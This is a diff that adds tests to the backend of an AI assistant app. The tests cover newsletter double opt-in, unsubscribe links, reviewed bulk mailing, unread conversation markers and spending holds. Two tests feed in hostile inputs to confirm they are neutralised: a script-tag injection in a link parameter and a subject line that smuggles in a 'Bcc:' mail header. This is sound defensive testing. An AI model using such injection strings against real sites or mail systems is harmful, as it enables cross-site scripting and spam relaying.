+  assert.match(wrong.page, /gilt nicht mehr/);
+  assert.match((await open('https://cloud.example/api/cloud/news/confirm?t="><script>')).page, /action="\?t=%22%3E%3Cscript%3E&amp;page=1"/);
+
+  // A second yes and a closed card leave it as it is, a no ends it at once.
+  await who.ask("PUT", "/cloud/news", { answer: "yes" });
+  await who.ask("PUT", "/cloud/news", { answer: "later" });
+  assert.equal((await standing()).state, "on");
+  assert.equal(lettersTo("nora@example.com").length, 1);
+  assert.deepEqual((await kept()).confirmed_at, confirmed);
+  assert.equal((await who.ask("PUT", "/cloud/news", { answer: "no" })).data.state, "off");
+  assert.ok((await kept()).ended_at);
+  assert.equal((await open(link, "POST")).status, 410, "an old link does not switch it on again");
+
+  const file = (await who.get("/cloud/export")).data.news[0];
+  assert.deepEqual([file.email, file.state, file.answer], ["nora@example.com", "off", "no"]);
+  assert.equal((await who.ask("DELETE", "/cloud/account", {})).status, 200);
+  assert.equal(await kept(), undefined);
+});
+
+test("a confirmation that comes too late counts for nothing", async () => {
+  const who = await signIn("spaet@example.com");
+  await who.ask("PUT", "/cloud/news", { answer: "yes" });
+  await pool.query("UPDATE news_consents SET confirm_until=now()-interval '1 minute' WHERE account_id=$1", [who.id]);
+  assert.equal((await who.get("/cloud/news")).data.state, "off");
+  assert.equal((await open(linkIn(lettersTo("spaet@example.com")[0], "confirm"), "POST")).status, 410);
+  await who.ask("PUT", "/cloud/news", { answer: "yes" });
+  assert.equal((await open(linkIn(lettersTo("spaet@example.com")[1], "confirm"), "POST")).status, 200);
+  post.down = true;
+  const other = await signIn("still@example.com"), failed = await other.ask("PUT", "/cloud/news", { answer: "yes" });
+  post.down = false;
+  assert.deepEqual([failed.status, failed.data.error], [502, m.texts("de").refused.mail]);
+});
+
+test("the question comes after Lukas was useful, at most twice, and never after a no", async () => {
+  const who = await signIn("frage@example.com"), ask = async () => (await who.get("/cloud/news")).data.ask;
+  const id = await who.chat();
+  const say = async (count) => { for (let i = 0; i < count; i++) await pool.query("INSERT INTO messages(conversation_id,role,content) VALUES($1,'assistant','gern')", [id]); };
+  await say(2);
+  await pool.query("UPDATE accounts SET created_at=now()-interval '2 days' WHERE id=$1", [who.id]);
+  assert.equal(await ask(), false, "two answers are not enough");
+  await say(1);
+  assert.equal(await ask(), true);
+  await pool.query("UPDATE accounts SET created_at=now() WHERE id=$1", [who.id]);
+  assert.equal(await ask(), false, "not on the first day");
+  await pool.query("UPDATE accounts SET created_at=now()-interval '2 days' WHERE id=$1", [who.id]);
+  await who.ask("PUT", "/cloud/news", { answer: "later" });
+  assert.equal(await ask(), false);
+  const wait = (days) => pool.query("UPDATE news_consents SET asked_at=now()-make_interval(days=>$2) WHERE account_id=$1", [who.id, days]);
+  await wait(29); assert.equal(await ask(), false);
+  await wait(31); assert.equal(await ask(), true);
+  await who.ask("PUT", "/cloud/news", { answer: "later" });
+  await wait(400); assert.equal(await ask(), false, "twice is enough");
+
+  const no = await signIn("nein@example.com"), chat = await no.chat();
+  await pool.query("INSERT INTO messages(conversation_id,role,content,rating) VALUES($1,'assistant','gern',NULL)", [chat]);
+  assert.equal((await no.get("/cloud/news")).data.ask, false);
+  await pool.query("UPDATE messages SET rating=true WHERE conversation_id=$1", [chat]);
+  assert.equal((await no.get("/cloud/news")).data.ask, true, "a thumbs up is a good moment");
+  await no.ask("PUT", "/cloud/news", { answer: "no" });
+  await pool.query("UPDATE news_consents SET asked_at=now()-interval '400 days' WHERE account_id=$1", [no.id]);
+  assert.equal((await no.get("/cloud/news")).data.ask, false);
+
+  const guest = phone((await phone().ask("POST", "/cloud/sign-in/guest", { device: "iPhone" + "N".repeat(30) })).data.token);
+  assert.deepEqual((await guest.get("/cloud/news")).data, { possible: false, ask: false, state: "off" });
+  assert.equal((await guest.ask("PUT", "/cloud/news", { answer: "yes" })).status, 404);
+  const quiet = new m.News(pool, undefined, async () => assert.fail("must not send"));
+  assert.equal((await quiet.standing(who.id, "de")).possible, false);
+  assert.equal(await quiet.answer(who.id, "yes", "de"), false);
+  assert.equal(await quiet.tick(), 0);
+});
+
+test("a letter goes out only after the owner has read it, and to nobody twice", async () => {
+  await pool.query("DELETE FROM news_consents");
+  const owner = await signIn("chef@example.com"), other = await signIn("keinchef@example.com");
+  for (const [method, route] of [["GET", ""], ["POST", ""], ["PUT", "/1"], ["DELETE", "/1"], ["POST", "/1/test"], ["POST", "/1/send"]]) assert.equal((await other.ask(method, "/cloud/news-mails" + route, method === "GET" ? undefined : { subject: "a", text: "b" })).status, 404);
+  await reader("eins@example.com"); await reader("two@example.com", "en");
+  const third = await reader("drei@example.com");
+  const waiting = await signIn("wartet@example.com"); await waiting.ask("PUT", "/cloud/news", { answer: "yes" });
+  post.letters.length = 0;
+
+  assert.equal((await owner.ask("POST", "/cloud/news-mails", { subject: "x" })).status, 400);
+  assert.equal((await owner.ask("POST", "/cloud/news-mails", { subject: "x", text: "y", subjectEn: "only half" })).status, 400);
+  const draft = { subject: "Idee\r\nBcc: a@b.de", text: "Hallo,\n\nschau <b>hier</b>: https://hareb.digital/lukas?a=1&b=2.\nBis bald", subjectEn: "Idea", textEn: "Hello" };
+  const made = await owner.ask("POST", "/cloud/news-mails", draft), id = made.data.id;
+  assert.equal(made.status, 201);
+  assert.deepEqual([made.data.subject, made.data.state, made.data.tested, made.data.reached], ["Idee Bcc: a@b.de", "draft", false, 0]);
+  const refused = await owner.ask("POST", `/cloud/news-mails/${id}/send`);
+  assert.deepEqual([refused.status, refused.data.error], [409, m.texts("de").newsTest]);
+  assert.equal((await owner.ask("POST", `/cloud/news-mails/${id}/test`)).status, 204);
+  assert.deepEqual(post.letters.map((letter) => [letter.to, letter.subject]), [["chef@example.com", "Idee Bcc: a@b.de"], ["chef@example.com", "Idea"]]);
+  await owner.ask("PUT", "/cloud/news-mails/" + id, { ...draft, subject: "Idee des Monats" });
+  assert.equal((await owner.ask("POST", `/cloud/news-mails/${id}/send`)).status, 409, "a changed letter has to be read again");
+  await owner.ask("POST", `/cloud/news-mails/${id}/test`);
+  post.letters.length = 0;
+  assert.equal(await news.tick(), 0);
+  assert.equal((await owner.ask("POST", `/cloud/news-mails/${id}/send`)).status, 202);
+  assert.equal((await owner.ask("PUT", "/cloud/news-mails/" + id, draft)).status, 400);
+  assert.equal((await owner.ask("DELETE", "/cloud/news-mails/" + id)).status, 404);
+
+  // The mail service is away: nobody is noted as reached, and it goes on later.
+  post.down = true;
+  await assert.rejects(news.tick(), /smtp/);
+  post.down = false;
+  assert.equal((await owner.get("/cloud/news-mails")).data.mails[0].reached, 0);
+  assert.equal(await news.tick(), 0, "not again right away");
+  await pool.query("UPDATE news_mails SET next_at=now()");
+  assert.deepEqual((await Promise.all([news.tick(), news.tick()])).sort(), [0, 3], "two instances share the work");
+  assert.deepEqual(post.letters.map((letter) => letter.to).sort(), ["drei@example.com", "eins@example.com", "two@example.com"]);
+  const list = (await owner.get("/cloud/news-mails")).data;
+  assert.deepEqual([list.readers, list.mails[0].state, list.mails[0].reached], [3, "sent", 3]);
+
+  const [letter] = lettersTo("drei@example.com"), off = linkIn(letter, "off");
+  assert.equal(letter.from, "L.U.K.A.S. <post@example.com>");
+  assert.deepEqual(letter.headers, { "List-Unsubscribe": `<${off}>`, "List-Unsubscribe-Post": "List-Unsubscribe=One-Click" });
+  assert.match(letter.text, /Abmelden: https[^\n]+\n\nHareb Digital\nMusterweg 1$/);
+  assert.match(letter.html, /&lt;b&gt;hier&lt;\/b&gt;: <a href="https:\/\/hareb\.digital\/lukas\?a=1&amp;b=2"[^>]*>[^<]*<\/a>\.<br>Bis bald/);
+  assert.doesNotMatch(letter.html, /<img|<b>/);
+  assert.match(lettersTo("two@example.com")[0].text, /^Hello\n\nYou get this e-mail/);
+  assert.equal((await open(off)).status, 200);
+  assert.equal((await third.get("/cloud/news")).data.state, "on", "a look is no goodbye");
+  assert.equal((await open(off, "POST")).status, 200);
+  assert.equal((await third.get("/cloud/news")).data.state, "off");
+  assert.equal((await open(off, "POST")).status, 200, "a second tap is no error");
+  assert.equal((await open(off + "x", "POST")).status, 410);
+
+  // More readers than one pass takes.
+  await pool.query(`WITH a AS (INSERT INTO accounts(id,name,email) SELECT gen_random_uuid(),'','leser'||g||'@example.com' FROM generate_series(1,${m.BATCH}) g RETURNING id, email)
+    INSERT INTO news_consents(account_id,email,language,answer,state,wording,asked,confirmed_at,off_token) SELECT id,email,'de','yes','on','x',1,now(),email FROM a`);
+  const next = (await owner.ask("POST", "/cloud/news-mails", { subject: "Zweite", text: "Text" })).data.id;
+  await owner.ask("POST", `/cloud/news-mails/${next}/test`);
+  await owner.ask("POST", `/cloud/news-mails/${next}/send`);
+  post.letters.length = 0;
+  post.refused = "eins@example.com";
+  assert.equal(await news.tick(), m.BATCH);
+  assert.equal(await news.tick(), 2);
+  post.refused = undefined;
+  assert.equal(new Set(post.letters.map((sent) => sent.to)).size, m.BATCH + 1, "one wrong address holds up nobody else");
+  assert.equal((await owner.get("/cloud/news-mails")).data.mails[0].reached, m.BATCH + 1);
+  assert.equal(new Set(post.letters.map((sent) => sent.key)).size, m.BATCH + 1);
+  assert.match(post.letters[0].key, new RegExp(`^news/${next}/[0-9a-f-]{36}$`));
+  assert.equal(lettersTo("two@example.com")[0].subject, "Zweite", "without an English version everybody gets the German one");
+  const gone = (await owner.ask("POST", "/cloud/news-mails", { subject: "Weg", text: "Text" })).data.id;
+  assert.equal((await owner.ask("DELETE", "/cloud/news-mails/" + gone)).status, 204);
+  await pool.query("DELETE FROM accounts WHERE email LIKE 'leser%'");
+});
+
 test("a guest asks without signing in, once per device, and keeps the conversation", async () => {
   const visitor = phone(), one = "iPhone" + "A".repeat(30), other = "iPhone" + "B".repeat(30);
   assert.equal((await visitor.ask("POST", "/cloud/sign-in/guest", {})).status, 400);
@@ -1339,6 +1684,37 @@ const due = (who) => pool.query("UPDATE jobs SET next_at=now()-interval '1 minut
 const listed = async (who) => (await who.get("/cloud/jobs")).data;
 /** One plan in the conversation, without the time the model would need. */
 const planned = async (who, more) => { provider.script = [plan(more), say("Ist geplant.")]; await who.talk(await who.chat(), "Mach das bitte jeden Morgen um 7"); return (await listed(who)).at(-1); };
+
+test("the list says where he works and where an answer waits", async () => {
+  const anna = await pro("liste@example.com"), first = await anna.chat("Erster"), second = await anna.chat("Zweiter");
+  const list = async () => (await anna.get("/anthropic/conversations")).data.map((chat) => [chat.id, chat.running, chat.unread]);
+  const seen = (chat, messageId) => anna.ask("POST", `/anthropic/conversations/${chat}/seen`, messageId === undefined ? undefined : { messageId });
+  assert.deepEqual(await list(), [[second, false, false], [first, false, false]]);
+  provider.script = [say("Eins.", { hold: true })];
+  const asking = anna.talk(first, "Hallo");
+  await until(() => provider.hold, "he answers");
+  assert.deepEqual(await list(), [[first, true, false], [second, false, false]], "the newest message is on top");
+  provider.hold(); provider.hold = undefined;
+  await asking;
+  assert.deepEqual((await list())[0], [first, false, true]);
+  const [, answer] = (await anna.get("/anthropic/conversations/" + first)).data.messages;
+  assert.equal((await list())[0][2], true, "loading is not looking");
+  assert.equal((await seen(first, answer.id)).status, 204);
+  assert.equal((await list())[0][2], false);
+  await anna.talk(first, "Und?");
+  await seen(first, answer.id);
+  assert.equal((await list())[0][2], true, "only what was shown counts as looked at");
+  await seen(first);
+  await seen(first, 1);
+  assert.equal((await list())[0][2], false, "an older window takes nothing back");
+  // A number from nowhere does not hide the next answer, and chats from before stay unmarked.
+  await seen(second, 2147483647);
+  await anna.talk(second, "Hallo");
+  assert.deepEqual((await list())[0], [second, false, true]);
+  await pool.query("UPDATE conversations SET seen_message_id=NULL WHERE id=$1", [second]);
+  assert.equal((await list())[0][2], false);
+  for (const odd of [0, "1", 2147483648]) assert.equal((await seen(second, odd)).status, 404, String(odd));
+});
 
 test("a planned job works on its own, once per time, and its result waits", async () => {
   const anna = await pro("auftrag@example.com"), eve = await pro("fremd@example.com"), chat = await anna.chat();
@@ -1966,7 +2342,8 @@ const english = { "accept-language": "en-GB" };
 test("every text exists in both languages, and the numbers in it are right", () => {
   const args = { filesTooBig: [4], sessionUsed: ["2026-12-30T10:00:00Z", "Europe/Berlin"], weekUsed: ["2026-12-30T10:00:00Z", "Europe/Berlin"], monthUsed: ["2026-12-30T10:00:00Z", "Europe/Berlin"], half: ["2026-12-30T10:00:00Z", "Europe/Berlin"],
     most: ["2026-12-31T10:00:00Z", "2026-12-30T10:00:00Z", "Europe/Berlin"], saving: ["2026-12-31T10:00:00Z", "Europe/Berlin"], share: [3], mailSubject: ["123456"], mail: ["123456"] };
-  const all = (language) => Object.fromEntries(Object.entries(m.texts(language)).flatMap(([name, value]) => name === "refused" ? Object.entries(value).map(([key, text]) => ["refused." + key, text]) : [[name, typeof value === "function" ? value(...args[name]) : value]]));
+  const spoken = (value, name) => typeof value === "object" ? Object.entries(value).flatMap(([key, part]) => spoken(part, name + (name.endsWith(".") ? "" : ".") + key)) : [[name, typeof value === "function" ? value("https://a.example", "Impressum") : value]];
+  const all = (language) => Object.fromEntries(Object.entries(m.texts(language)).flatMap(([name, value]) => name === "news" ? spoken(value, "news.") : name === "refused" ? Object.entries(value).map(([key, text]) => ["refused." + key, text]) : [[name, typeof value === "function" ? value(...args[name]) : value]]));
   const de = all("de"), en = all("en");
   assert.deepEqual(Object.keys(en), Object.keys(de));
   for (const name of Object.keys(de)) assert.ok(de[name].length > 8 && en[name].length > 7 && de[name] !== en[name] && !/[äöüß]|undefined/.test(en[name]) && !/undefined/.test(de[name]), name);
@@ -2134,7 +2511,18 @@ test("an invitation to Pro does not take Max away, and nothing breaks without an
   const found = await m.planOf(pool, anna.id, config.grants);
   assert.deepEqual([found.plan.name, found.share, !!found.purchase], ["max", 1, true]);
   const nobody = await m.standing(pool, randomUUID(), config.grants, true);
-  assert.deepEqual([nobody.plan.name, nobody.session.leftPercent, nobody.left.instant], ["free", 100, 50_000]);
+  assert.deepEqual([nobody.plan.name, nobody.session.leftPercent, nobody.left], ["free", 100, { strong: 0, instant: 50_000, search: 50_000, reserve: 0, background: 0 }]);
+});
+
+test("the most an answer may cost is only set aside when the month could get too short for all of them", async () => {
+  const anna = await pro("knapp@example.com");
+  // 7 USD are left for the strong part. Three answers at a time and five more things: eight times the most has to fit.
+  const held = async (most) => {
+    assert.equal((await m.standing(pool, anna.id, config.grants, true)).left.strong, 7_000_000);
+    await m.hold(pool, anna.id, config.grants, 5, { model: "x", pot: "strong", micros: 200_000, most });
+    return (await pool.query("DELETE FROM charges WHERE account_id=$1 RETURNING micros::float8 AS micros", [anna.id])).rows[0].micros;
+  };
+  assert.deepEqual([await held(1_000_000), await held(800_000)], [1_000_000, 200_000]);
 });
 
 test("thoughts, a broken line and an answer without a word", async () => {
